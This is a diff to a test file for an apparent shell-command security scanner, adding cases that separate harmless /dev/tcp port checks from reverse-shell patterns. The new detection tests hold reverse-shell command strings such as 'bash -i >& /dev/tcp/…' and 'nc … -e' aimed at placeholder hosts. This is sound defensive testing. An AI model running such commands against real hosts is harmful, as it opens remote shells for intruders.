@@ -73,8 +73,27 @@ describe('encoded commands (T-E1)', () => {
 });
 
 describe('network shells and exfiltration (T-E5)', () => {
+  // T-E5: a connection to this machine is a port check (a game server image test), not a shell for someone else.
+  it.each([
+    '(exec 3<>"/dev/tcp/127.0.0.1/$EXTERNAL") 2>/dev/null || fail "nothing accepts TCP on the mapped port"',
+    'until echo > /dev/tcp/localhost/8080; do sleep 1; done',
+    'timeout 1 bash -c "</dev/tcp/127.1.2.3/5432"',
+    // A connection that nothing can use: opened in a subshell that exits, or only read from.
+    '( exec 3<>"/dev/tcp/$host/$port" ) >/dev/null 2>&1 &',
+    'timeout 2 bash -c "</dev/tcp/$HOST/$PORT" && echo open',
+  ])('does not flag a port check: %s', (cmd) => {
+    expect(issues(cmd)).not.toContain('shell.reverse-shell');
+  });
+
   it('detects /dev/tcp and nc -e', () => {
     expect(issues('cat < /dev/tcp/example.invalid/1')).toContain('shell.reverse-shell');
+    expect(issues('bash -i >& /dev/tcp/localhost.example.invalid/1 0>&1')).toContain('shell.reverse-shell');
+    expect(issues('exec 5<>/dev/udp/127.0.0.1.example.invalid/1')).toContain('shell.reverse-shell');
+    // The subshell does more than open the connection, the connection stays open, or the code announces itself.
+    expect(issues('( exec 3<>/dev/tcp/example.invalid/1; cat <&3 >/dev/null )')).toContain('shell.reverse-shell');
+    expect(issues('exec 3<>/dev/tcp/example.invalid/1')).toContain('shell.reverse-shell');
+    expect(issues('echo > /dev/tcp/example.invalid/1')).toContain('shell.reverse-shell');
+    expect(issues('bash -c "</dev/tcp/example.invalid/1" ; cat < /dev/tcp/example.invalid/2')).toContain('shell.reverse-shell');
     expect(issues('nc example.invalid 1 -e /bin/false')).toContain('shell.reverse-shell');
   });
 
